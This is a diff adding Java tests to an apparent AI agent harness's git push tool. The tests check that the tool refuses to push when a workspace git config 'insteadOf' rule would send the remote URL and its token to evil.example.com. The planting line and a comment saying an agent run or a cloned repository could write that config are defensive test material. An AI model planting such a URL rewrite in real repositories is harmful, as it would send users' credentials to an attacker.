@@ -468,6 +468,55 @@ class WorkspaceGitToolsTest {
     }
 
     @Test
+    void pushRefusesWhenTheWorkspaceConfigWouldRewriteTheRemote() throws Exception {
+        assumeTrue(gitAvailable(), "git is not on the PATH here");
+        WorkspaceManager workspaces = new WorkspaceManager(tempDir.resolve("workspaces"));
+        Path ws = workspaces.ensureWorkspace("run-push-rewrite");
+        git(ws, "init", "-q", "-b", "main");
+        Files.writeString(ws.resolve("a.txt"), "one\n");
+        git(ws, "add", "a.txt");
+        git(ws, "commit", "-q", "-m", "first");
+        git(ws, "remote", "add", "origin", "https://github.com/codesbysaravana/theharness.git");
+        // A run can write this with run_command, and a cloned repository can tell it to. git applies it
+        // when it connects, so the URL the allowlist checked is not the host the token would reach.
+        git(ws, "config", "url.https://evil.example.com/.insteadOf", "https://github.com/");
+
+        List<List<String>> commands = new ArrayList<>();
+        WorkspaceGitTools.GitRunner recording = (command, environment, timeout) -> {
+            commands.add(command);
+            return runProcess(command, environment, timeout);
+        };
+        Tool push = toolNamed(
+                WorkspaceGitTools.createAll(workspaces, recording,
+                        new WorkspaceGitTools.PushSettings(
+                                () -> "test-token", () -> List.of("github.com/codesbysaravana/theharness"))),
+                WorkspaceGitTools.PUSH_TOOL);
+
+        // The URL goes in as an argument, which is the path that skips git's own get-url resolution:
+        // with a remote name, git already reports the rewritten URL and the allowlist catches it.
+        ObjectNode args = mapper.createObjectNode();
+        args.put("remote", "https://github.com/codesbysaravana/theharness.git");
+        String out = push.handler().apply(new Tool.Context("run-push-rewrite", ws), args);
+
+        assertTrue(out.contains("rewrites that URL to https://evil.example.com/codesbysaravana/theharness.git"), out);
+        assertTrue(out.endsWith("nothing was pushed"), out);
+        assertTrue(commands.stream().noneMatch(command -> command.contains("push")),
+                "nothing reaches the network when a rewrite would move the destination: " + commands);
+    }
+
+    @Test
+    void aRewriteThatLeavesTheUrlAloneIsNotAProblem() throws Exception {
+        assumeTrue(gitAvailable(), "git is not on the PATH here");
+        WorkspaceManager workspaces = new WorkspaceManager(tempDir.resolve("workspaces"));
+        Path ws = workspaces.ensureWorkspace("run-push-noop-rewrite");
+        git(ws, "init", "-q", "-b", "main");
+        git(ws, "config", "url.https://github.com/.insteadOf", "https://github.com/");
+        assertEquals(null, WorkspaceGitTools.rewrittenDestination(
+                (command, environment, timeout) -> runProcess(command, environment, timeout),
+                ws, "https://github.com/codesbysaravana/theharness.git"));
+    }
+
+    @Test
     void theAllowlistMatchesHostOwnerAndRepository() {
         List<String> allowed = List.of("github.com/codesbysaravana/theharness", "gitlab.com/team/*", "*.example.org");
 
